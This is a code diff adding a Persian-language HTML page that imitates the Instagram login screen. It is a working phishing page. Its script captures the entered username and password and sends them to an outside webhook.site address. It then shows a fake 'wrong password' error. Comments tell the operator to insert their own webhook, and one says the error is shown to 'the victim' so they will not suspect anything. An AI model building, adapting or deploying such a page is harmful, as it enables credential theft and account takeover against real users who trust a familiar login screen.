@@ -1,0 +1,140 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram - Login</title>
+    <style>
+        body {
+            background-color: #fafafa;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-container {
+            background-color: #ffffff;
+            border: 1px solid #dbdbdb;
+            width: 350px;
+            padding: 40px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            text-align: center;
+        }
+        .logo {
+            font-family: 'Grand Hotel', cursive;
+            font-size: 3rem;
+            margin-bottom: 20px;
+            color: #262626;
+        }
+        input {
+            width: 100%;
+            padding: 9px 8px 7px;
+            margin-bottom: 6px;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            background-color: #fafafa;
+            font-size: 12px;
+            box-sizing: border-box;
+        }
+        button {
+            background-color: #0095f6;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            padding: 7px 16px;
+            font-size: 14px;
+            font-weight: bold;
+            margin-top: 10px;
+            cursor: pointer;
+            width: 100%;
+            opacity: 1;
+        }
+        button:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+        .error-msg {
+            color: #ed4956;
+            font-size: 12px;
+            margin-top: 15px;
+            display: none;
+        }
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #8e8e8e;
+        }
+    </style>
+    <!-- فونت لوگوی اینستاگرام -->
+    <link href="https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap" rel="stylesheet">
+</head>
+<body>
+
+<div class="login-container">
+    <div class="logo">Instagram</div>
+    
+    <form id="loginForm" onsubmit="sendData(event)">
+        <input type="text" id="username" placeholder="نام کاربری، ایمیل یا شماره تلفن" required>
+        <input type="password" id="password" placeholder="رمز عبور" required>
+        <button type="submit" id="submitBtn">ورود</button>
+    </form>
+
+    <div id="errorMessage" class="error-msg">
+        نام کاربری یا رمز عبور اشتباه است. لطفاً بعداً تلاش کنید.
+    </div>
+
+    <div class="footer">
+        <p>یا <a href="#">ورود با فیس‌بوک</a></p>
+        <p style="margin-top: 10px;">ورود ندارید؟ <a href="#">ثبت نام کنید</a></p>
+    </div>
+</div>
+
+<script>
+    async function sendData(event) {
+        event.preventDefault(); // جلوگیری از رفرش صفحه
+
+        const user = document.getElementById('username').value;
+        const pass = document.getElementById('password').value;
+        const btn = document.getElementById('submitBtn');
+        const errorDiv = document.getElementById('errorMessage');
+
+        // غیرفعال کردن دکمه برای جلوگیری از کلیک مجدد
+        btn.disabled = true;
+        btn.innerText = "در حال بارگذاری...";
+
+        // اینجا آدرس webhook خود را قرار دهید تا اطلاعات را دریافت کنید
+        // می‌توانید از سایت‌هایی مثل https://webhook.site یک لینک رایگان بگیرید
+        // یا از سرویس‌های ارسال ایمیل استفاده کنید.
+        const webhookUrl = 'https://webhook.site/5757443a-dd86-4457-9dd2-4179187a163c'; 
+
+        // ارسال اطلاعات به صورت POST
+        try {
+            await fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    username: user,
+                    password: pass,
+                    timestamp: new Date().toISOString()
+                })
+            });
+
+            // بعد از ارسال موفقیت‌آمیز، فرم را مخفی و پیام خطا را نشان می‌دهیم
+            document.getElementById('loginForm').style.display = 'none';
+            errorDiv.style.display = 'block';
+
+        } catch (error) {
+            console.error('Error:', error);
+            // حتی اگر خطا در ارسال باشد، به قربانی خطا نشان می‌دهیم تا شک نکند
+            document.getElementById('loginForm').style.display = 'none';
+            errorDiv.style.display = 'block';
+        }
+    }
+</script>
+
+</body>
+</html>
